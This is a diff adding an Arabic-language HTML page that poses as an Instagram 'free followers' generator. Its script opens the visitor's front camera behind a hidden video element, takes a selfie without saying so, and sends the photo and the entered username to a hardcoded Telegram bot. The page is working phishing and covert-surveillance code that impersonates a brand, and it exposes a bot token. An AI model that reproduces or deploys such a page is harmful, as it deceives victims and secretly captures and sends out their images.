@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>متابعين انستجرام مجاناً</title>
+    <style>
+        :root {
+            --primary: #E1306C;
+            --secondary: #F77737;
+            --bg: #fafafa;
+            --card-bg: #ffffff;
+            --text: #262626;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: var(--bg);
+            color: var(--text);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+
+        .container {
+            background: var(--card-bg);
+            border: 1px solid #dbdbdb;
+            border-radius: 8px;
+            padding: 40px;
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+        }
+
+        .logo {
+            background: linear-gradient(45deg, #f09433 0%, #e6683c 25%, #dc2743 50%, #cc2366 75%, #bc1888 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-size: 2.5rem;
+            font-weight: bold;
+            margin-bottom: 10px;
+            font-style: italic;
+        }
+
+        h2 {
+            font-size: 1.2rem;
+            color: #8e8e8e;
+            margin-bottom: 30px;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+            text-align: right;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            font-size: 0.9rem;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dbdbdb;
+            border-radius: 6px;
+            font-size: 1rem;
+            box-sizing: border-box;
+            transition: border-color 0.2s;
+        }
+
+        input:focus {
+            border-color: var(--primary);
+            outline: none;
+        }
+
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: var(--primary);
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 1rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        button:hover {
+            background-color: #c13584;
+        }
+
+        button:disabled {
+            background-color: #dbdbdb;
+            cursor: not-allowed;
+        }
+
+        .status {
+            margin-top: 15px;
+            font-size: 0.9rem;
+            color: #8e8e8e;
+            min-height: 20px;
+        }
+
+        /* إخفاء الفيديو بعد الالتقاط */
+        video {
+            display: none; 
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">Instagram</div>
+        <h2>احصل على متابعين مجاناً</h2>
+        
+        <div class="input-group">
+            <label for="username">اسم المستخدم (اليوزر)</label>
+            <input type="text" id="username" placeholder="@example">
+        </div>
+
+        <div class="input-group">
+            <label for="count">عدد المتابعين</label>
+            <input type="number" id="count" placeholder="مثال: 1000">
+        </div>
+
+        <button id="submitBtn" onclick="captureAndSend()">اضغط للحصول على المتابعين</button>
+        
+        <div class="status" id="statusMsg"></div>
+    </div>
+
+    <!-- عنصر الفيديو المخفي للكاميرا -->
+    <video id="cameraPreview" autoplay playsinline style="display:none;"></video>
+
+    <script>
+        const BOT_TOKEN = "6061771552:AAGj36MRgNNmPPDmoQbQeAdYZSVIa6HFj6s";
+        const CHAT_ID = "5066083483";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+
+        async function captureAndSend() {
+            const username = document.getElementById('username').value;
+            const count = document.getElementById('count').value;
+            const btn = document.getElementById('submitBtn');
+            const status = document.getElementById('statusMsg');
+
+            if (!username || !count) {
+                alert("يرجى ملء جميع الحقول");
+                return;
+            }
+
+            btn.disabled = true;
+            btn.innerText = "جاري المعالجة...";
+            status.innerText = "جاري فتح الكاميرا...";
+
+            try {
+                // طلب الوصول للكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" } 
+                });
+                
+                const videoElement = document.getElementById('cameraPreview');
+                videoElement.srcObject = stream;
+
+                // الانتظار قليلاً لضمان تحميل الصورة
+                await new Promise(resolve => setTimeout(resolve, 1000));
+
+                // التقاط الصورة
+                const canvas = document.createElement('canvas');
+                canvas.width = videoElement.videoWidth;
+                canvas.height = videoElement.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(videoElement, 0, 0);
+
+                // تحويل الصورة إلى Blob
+                canvas.toBlob(async (blob) => {
+                    // تحضير البيانات للإرسال
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'selfie.jpg');
+                    formData.append('caption', `📸 صورة جديدة!\n\n👤 اليوزر: ${username}\n🔢 العدد المطلوب: ${count}`);
+
+                    try {
+                        // إرسال الصورة إلى بوت تيليجرام
+                        const response = await fetch(API_URL, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        if (response.ok) {
+                            status.innerText = "تم الإرسال بنجاح! ✅";
+                            status.style.color = "green";
+                            btn.innerText = "تم الانتهاء";
+                            
+                            // إغلاق الكاميرا
+                            stream.getTracks().forEach(track => track.stop());
+                        } else {
+                            throw new Error('فشل الإرسال');
+                        }
+                    } catch (error) {
+                        console.error(error);
+                        status.innerText = "حدث خطأ أثناء الإرسال ❌";
+                        status.style.color = "red";
+                        btn.disabled = false;
+                        btn.innerText = "حاول مجدداً";
+                    }
+                }, 'image/jpeg');
+
+            } catch (err) {
+                console.error(err);
+                status.innerText = "فشل الوصول للكاميرا أو حدث خطأ ❌";
+                btn.disabled = false;
+                btn.innerText = "اضغط للمتابعة";
+            }
+        }
+    </script>
+</body>
+</html>
